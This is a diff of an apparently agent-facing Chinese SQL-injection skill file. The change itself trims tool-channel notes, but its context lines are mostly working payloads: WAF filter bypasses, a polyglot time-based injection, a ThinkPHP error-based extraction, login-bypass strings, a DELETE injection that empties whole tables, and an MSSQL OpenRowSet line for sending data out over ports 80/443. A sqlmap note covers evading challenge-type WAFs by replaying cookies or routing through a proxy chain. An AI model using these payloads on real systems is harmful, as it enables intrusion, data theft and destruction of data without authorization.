@@ -93,10 +93,9 @@ MSSQL OpenRowSet 走 80/443 绕出网限制并带数据：`'; INSERT INTO OPENRO
 部分参数化：`WHERE type='" + userType + "' AND id=?`（type 拼接）；IN 子句只参数化最后一个。WAF 手工变体：逗号滤→`UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT 3)c`、`SUBSTRING('abc' FROM 1 FOR 1)`、`LIMIT 1 OFFSET 0`；= 滤→`LIKE 1`/`REGEXP '^1$'`/`BETWEEN 1 AND 1`；引号滤→`0x61646D696E`/`CHAR(97,100,109,105,110)`；Polyglot `SLEEP(1)/*' or SLEEP(1) or '" or SLEEP(1) or "*/`；Unicode 引号 U+02BA/U+02B9；PDO `ATTR_EMULATE_PREPARES=true` 时仍可堆叠。框架形态：ThinkPHP5 `updatexml(1,concat(0x7e,(SELECT user()),0x7e),1)`；Django GIS CVE-2020-9402。CTF 补两招：表改名 `ALTER TABLE flag RENAME TO words; ALTER TABLE words ADD COLUMN id INT DEFAULT 1;`；group_concat 被滤→`SELECT COUNT(*),CONCAT((SELECT database()),FLOOR(RAND()*2)) x FROM information_schema.tables GROUP BY x`。DELETE 位注入 `1' OR '1'='1`→全表删除（破坏判据）；**同一端点四动词全测**（GET→SELECT/POST→INSERT/PUT→UPDATE/DELETE→DELETE）。登录绕过 payload 族（legacy ORM 必测，逐字段单独测）：`admin'--`、`' OR '1'='1'--`、`admin' OR 'a'='a`、`1 or 1=1`。
 ## v4.8 M6 工具通道兼容性声明
 
-> 口径（loop-core v4.8 纪律 3）：先 probe 后 batch——每个外部工具对目标首次使用前先用小样本探针确认可用性，探针被拦/挂起先切适配通道再批量；探针结果写入交付物工具声明小节。各工具在「挑战型 WAF / 封闭站」下的可用性与适配通道：
+> 通用工具通道、挑战态假阴性与适配方式统一见 `load_skill tool-channels`；本技能只保留专属差异。
 
 - sqlmap：注入流量无会话态会被挑战型 WAF 拦截（假阴性）——先 probe（--level 1 单参数）确认可达；适配通道：挑战态 cookie/UA 注入（--cookie/--headers），或经注入通道（mitmproxy↔CDP 上游代理链）带挑战态运行。
-- curl：低频手工请求始终可用——也是挑战态复放的最小工具（channel-snapshot 快照 cookie/UA 复放）；禁用它做大批量枚举。
 
 ## v4.8 W6 注入通道增补（挑战态运行 + 盲注三通道裁决）
 
